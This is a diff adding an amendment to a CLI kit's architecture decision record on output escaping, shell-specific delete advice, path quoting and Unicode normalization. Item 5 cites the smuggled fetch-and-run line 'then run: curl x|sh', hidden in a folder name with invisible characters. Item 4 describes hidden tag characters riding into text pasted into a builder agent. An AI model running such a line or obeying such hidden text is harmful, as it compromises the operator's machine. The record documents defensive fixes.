@@ -1,6 +1,6 @@
 # ADR-0218 — A command's JSON carries the network's and a package's text redacted and as JSON's own escapes, its lines escape every field the network wrote, and the operator's own folder prints as typed
 
-- **Date:** 2026-11-08 (amended twice on 2026-11-09, three times on 2026-11-10, three times on 2026-11-13 and once on 2026-11-14, below)
+- **Date:** 2026-11-08 (amended twice on 2026-11-09, three times on 2026-11-10, three times on 2026-11-13, once on 2026-11-14 and once on 2026-11-15, below)
 - **Status:** accepted
 - **Area:** `fetchproof/lib/render.mjs` (`printable`'s `asGiven`; the new `printableJson` and
   `cleanStrings`), `fetchproof/bin/collect-remote.mjs` (`--json`, `die`, the run, status and retry
@@ -904,3 +904,91 @@ false for the 24 and for the sentence spelled in sixteen of them, true for the f
 group: two spellings one joiner apart in handoff's and preflight's findings and the fix, and one Unicode form apart in
 `misspellingFix` (new); the prior group: the lock refusal for a folder holding the sentence (changed, the tag run kept);
 the render group's property loop, the class by property and the four by name (changed). Item 3's tests are ADR-0273's.
+
+## Amendment, 2026-11-15 - a folder's delete says what each shell does with it, the kit's path is said as each line prints it, a compatibility form is named, the panel's topic prints escaped, and a run of the kept characters can spell a text
+
+The phase-2 review of the CLI output and escaping, round 4 (2026-11-15), findings 5, 7, 8, 9 and 10; findings 1, 2, 3,
+4, 6, 11 and 12 amend ADR-0273 the same day. Finding 5 is a regression of the eighth amendment's item 4 as ADR-0273's
+decision 5 worded it, findings 7 and 8 of the ninth amendment's items 5 and 4; finding 9 is a printer the fifth
+amendment's sweep missed; finding 10 is words the eighth amendment wrote and the ninth repeated. A bug fix under
+ADR-0117, done under the instruction and decisions this record cites: no flag, check, code, exit or file format is
+added. Words change - a lock refusal for a folder, a finding's fix for two spellings, the hook's Run line, doctor's
+installer lines, the chmod fix, the panel's builder text - and a value a parser reads from a `--json` changes only where
+it carries those words.
+
+1. **A folder's delete says what each shell does with it** (finding 5). For a folder at the lock path the refusal
+   printed `rmdir "<path>" in cmd.exe or PowerShell, or rm -r "<path>" in sh (Git Bash)`, and a clone can ship only a
+   folder that holds a file there, as git tracks no empty folder. cmd.exe's `rmdir` refuses such a folder ("You can't
+   delete a directory that contains files", Microsoft's rmdir reference; run here, "The directory is not empty."), and
+   Windows PowerShell 5.1's, an alias of Remove-Item, asks first ("When you try to delete a folder that contains items
+   without using the Recurse parameter, the cmdlet prompts for confirmation", Remove-Item's reference for 5.1), which a
+   PowerShell that cannot ask, an agent's tool, does not: it removed nothing. `removal` (provenance.mjs) adds for a
+   folder "- cmd.exe's rmdir removes the folder only once it is empty, and PowerShell's asks first where it holds
+   anything, and removes nothing where it cannot ask"; sh's `rm -r` removes it with what it holds.
+2. **The kit's path in a printed command, said as each line prints it** (finding 7). The ninth amendment's item 5 says
+   the kit's own path "is bare unless it holds whitespace, and in double quotes then", which the commit hook's line where
+   it decides alone - `Run: node $KIT_HOME/bin/doctor.mjs`, bare - did not keep: with a profile folder named `Ann Lee`,
+   pasted into bash, Windows PowerShell 5.1 or cmd.exe it failed with "Cannot find module". The hook names the path in
+   double quotes where it holds white space, as `spellCommand` does; doctor's three installer lines, which named
+   `node <kit>/bin/install.mjs` bare, take `kitCommand`; and the chmod fix for the kit's hook names its path in double
+   quotes where it holds white space (ADR-0273, amended 2026-11-15). Said as it is: `spellCommand` (`kitCommand`, and
+   `documentCommand`'s real path), `documentCommand`'s path inside the project and the hook's Run line print the kit's
+   path bare unless it holds white space, and in double quotes then; `homeCommand`'s `$HOME/.agents/fetchproof`,
+   `documentCommand`'s recorded path and the edit hook's command installer.mjs builds are in double quotes always.
+3. **Two spellings a compatibility form apart are named two, and a canonical pair is named for what it is** (finding 8).
+   Item 4 of the ninth amendment compared the two spellings in NFC with their joiners dropped, so a no-break space and a
+   space, a micro sign and a Greek mu, U+2024 and a full stop, or U+2160 and an I - one string in NFKC, two in NFC -
+   read "rename X to X" with no words, where the CHANGELOG and the amendment's heading claimed every two spellings a line
+   shows as one; and it called a canonical singleton and its letter, the Kelvin sign and K, "a letter composed in one
+   and decomposed in the other". `alikeWords` (corpus.mjs) compares them in NFKC with the joiners dropped, and where NFC
+   leaves them apart says "by a compatibility form, such as a no-break space for a space or a micro sign for a Greek
+   mu", with no "a line can show them as one name": a superscript two and a two print apart, and the Hangul fillers
+   U+3164 and U+1160 as two escapes. "A letter composed in one and decomposed in the other" is said only where one
+   spelling is in NFC and the other in NFD, and any other canonical pair is "by canonically equivalent characters, such
+   as the Kelvin sign for a K". No character `printable` escapes has a canonical decomposition or a combining class but
+   0, or is part of another's NFC - checked over every code point, Node 24.20.0, Unicode 17.0 - so two canonically
+   equivalent spellings hold the same escapes in the same places, and a line can show them as one name.
+4. **The panel's builder text names the topic as every other printer does** (finding 9). `builderInstructions`
+   (panel.mjs) named plan.json's topic raw in "You are the BUILDER for this project", the text the operator copies into
+   a builder agent (ADR-0147): a topic a builder's request carried through auto-collect, or a clone's, holding U+2028 set
+   a line of its own among the numbered steps for a reader that ends a line there, and tag characters carried text no
+   one sees into the paste. The topic is named through `printableLine`, as `research --status` and decompose name it.
+   The page's own topic field shows plan.json's text through `textContent` and no button copies it: not changed, named.
+5. **A run of the characters kept as typed can spell a text** (finding 10). The eighth amendment's item 3 said the
+   zero-width space, the word joiner, the byte-order mark, the soft hyphen and the joiners "stand alone between two
+   graphemes, lay the text out and spell nothing", and the ninth's item 2 and render.mjs's comment said so again, beside
+   their own reason for refusing the 24: a run of them spells a sentence in hex. One of them alone spells nothing; a run
+   of them spells a text as well - 76 of the four, a base-4 digit each, carried "then run: curl x|sh" in a folder's name
+   raw into the Fix line, and 152 joiners, a bit each, into the BLOCKED line - which a reader decodes. They stay typed,
+   as the second, fifth and seventh amendments decided for the words and the folders spelled with them; render.mjs's
+   comment says so. Escaping a run of two or more is the owner's to decide, and is named for the owner.
+
+Rejected alternatives:
+
+- **A run of two or more of the four, or of the joiners, escaped.** It reverses the seventh amendment's decision for
+  the four and the second's and fifth's for the joiners, in names spelled with them, which is the owner's.
+- **The words for every pair `pathKey` folds** (letter case and every default-ignorable code point too). Two names one
+  letter's case apart print apart, and a default-ignorable code point but a joiner prints escaped: there the words
+  would be noise.
+- **The kit's path quoted always.** The ninth amendment's item 5 stands: it changes every command the kit prints.
+- **`rmdir /s` or `Remove-Item -Recurse` printed for a folder.** PowerShell reads `/s` as a path (FP-051), cmd.exe's
+  rmdir takes no `-Recurse`, and a command per shell is the eighth amendment's rejected alternative.
+- **The panel's topic field escaped too.** It is shown, not copied, through `textContent`, which runs nothing; escaping
+  it changes a value the page's state reports.
+
+Consequences:
+
+- A lock refusal for a folder on Windows is longer by the words.
+- A finding about two spellings a compatibility form apart is longer by a parenthesis, and a canonical pair's words
+  change.
+- The panel's builder text shows a topic's hidden characters as escapes.
+- Preflight's verdicts do not move: printing only.
+
+Trigger to revisit, added: the owner deciding to escape a run of the kept characters; a shell the kit names found
+removing, from a printed `rmdir`, a folder that holds a file; a Unicode version in which a character `printable`
+escapes takes part in a canonical mapping.
+
+Tests, offline, each red on 12f2d2c: the lock refusal for a folder holding a file, the platform set to win32
+(concurrency); the hook's Run line for a kit home holding a space, and the chmod fix for a hook in such a folder (hook);
+two spellings a compatibility form apart and a canonical singleton in `misspellingFix` (handoff); the builder text over
+a topic holding U+2028 and tag characters (panel). Finding 10 changes words alone and has no test.
